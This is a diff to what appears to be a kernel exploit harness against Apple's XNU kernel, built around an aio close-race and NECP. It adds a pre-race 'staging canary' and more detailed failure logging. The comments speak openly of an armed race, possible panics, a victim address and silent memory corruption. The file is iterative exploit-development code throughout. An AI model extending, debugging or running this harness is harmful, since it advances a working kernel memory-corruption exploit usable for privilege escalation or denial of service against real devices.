@@ -58,7 +58,7 @@
 
 /* v3 (2026-12-13): the address map BEFORE the second put, the SELF reclaim
    mode, and the honest flow verdict. */
-#define T8_BUILD @"t8-necp-reclaim-v5-selfbudget"   /* v4: the witness map (the
+#define T8_BUILD @"t8-necp-reclaim-v6-stagingcanary"   /* v4: the witness map (the
    receipt: the armed race HIT + 512/512 flows + SURVIVED — but the
    silent-corruption receipt was discarded with the fd close). */
 
@@ -181,6 +181,11 @@ static struct aiocb t8_self_cb[T8_SELF_N];
 static int t8_self_kq = -1, t8_self_prfd = -1, t8_self_pwfd = -1;
 static int t8_self_n = 0;
 static int t8_self_errno = 0;   /* v5: why staging stopped (0 = never attempted/ok) */
+static int t8_self_rc = 0;      /* v6: the raw aio_read return (errno=0 with rc!=0
+                                  falsified the budget theory — log both) */
+static int t8_canary_n = -1;    /* v6: PRE-RACE staging canary (1 entry, STEP3):
+                                  canary ok + post-close fail = the close/race
+                                  context kills staging, not the aio budget */
 static volatile int t8_self_mode = 0;
 
 static void t8_fire_self(void) {
@@ -201,7 +206,7 @@ static void t8_fire_self(void) {
         cb->aio_sigevent.sigev_signo = t8_self_kq;
         cb->aio_sigevent.sigev_value.sival_ptr = cb;
         int arc = t8_aio_read(cb);
-        if (arc != 0) { t8_self_errno = errno; break; }   /* v5: was silent */
+        if (arc != 0) { t8_self_errno = errno; t8_self_rc = arc; break; }
         t8_self_n++;
     }
 }
@@ -406,6 +411,43 @@ static void *t8_closer(void *arg) {
         return out;
     }
     t8_log("STEP3 t8_race_arm.txt PRESENT — the armed race. PANIC-POSSIBLE.");
+    if (t8_self_mode) {
+        /* v6 canary: ONE self-shaped entry staged and reaped BEFORE the race.
+           If this works, the aio channel is healthy and any post-close
+           staging failure is the close/race context, not budget. */
+        int p[2] = { -1, -1 };
+        int ckq = kqueue();
+        if (ckq >= 0 && pipe(p) == 0) {
+            struct aiocb ccb;
+            memset(&ccb, 0, sizeof ccb);
+            ccb.aio_fildes = p[0];
+            ccb.aio_buf = t8_buf;
+            ccb.aio_nbytes = 1;
+            ccb.aio_sigevent.sigev_notify = SIGEV_KEVENT;
+            ccb.aio_sigevent.sigev_signo = ckq;
+            int crc = t8_aio_read(&ccb);
+            int cerrno = errno;
+            t8_canary_n = (crc == 0) ? 1 : 0;
+            if (crc == 0) {
+                char one[1] = { 'Z' };
+                (void)write(p[1], one, 1);
+                for (int i = 0; i < 100000; i++) {
+                    if (aio_error(&ccb) != EINPROGRESS) break;
+                    usleep(10);
+                }
+                (void)aio_cancel(p[0], &ccb);
+                if (aio_error(&ccb) != EINPROGRESS) (void)aio_return(&ccb);
+            }
+            close(ckq); close(p[0]); close(p[1]);
+            t8_log("STEP3 canary: pre-race staging %s (rc=%d errno=%d)",
+                   t8_canary_n == 1 ? "OK — the aio channel is healthy" : "FAILED",
+                   crc, cerrno);
+        } else {
+            if (ckq >= 0) close(ckq);
+            t8_canary_n = 0;
+            t8_log("STEP3 canary: kqueue/pipe setup failed");
+        }
+    }
     t8_log("      ONE TAP PER FRESH BOOT. The second put fires at the teardown.");
     /* v2.1 the TRAIN gate: the aio close-race mechanics + the NECP ABI were
        decoded on the xnu-12377 family (23F77 / 23H30). The 21.x trains (12
@@ -547,10 +589,13 @@ static void *t8_closer(void *arg) {
     t8_log("STEP5b self mode=%s self entries pending=%d",
            t8_self_mode ? "ON" : "off", t8_self_n);
     if (t8_self_mode && t8_self_n == 0)
-        t8_log("STEP5b self staging FAILED at entry 0: aio_read errno=%d "
-               "(the per-process aio in-flight budget was already spent — v5 "
-               "caps T8_SELF_N at 12 and spends less before this point)",
-               t8_self_errno);
+        t8_log("STEP5b self staging FAILED at entry 0: aio_read rc=%d errno=%d "
+               "(v6: errno=0 with a failure is NOT the aio budget — with the "
+               "pre-race canary=%s this splits budget-vs-close/race-context)",
+               t8_self_rc, t8_self_errno,
+               t8_canary_n == 1 ? "OK so the close/race context kills staging" :
+               t8_canary_n == 0 ? "ALSO FAILED pre-race — the aio channel itself" :
+               "not run");
     /* v4: when the racer's knote is invisible (nv=0) the deltas still mean
        something against the SAME-BOOT anchor E1. */
     uint64_t anchor5b = victim ? victim : e1;
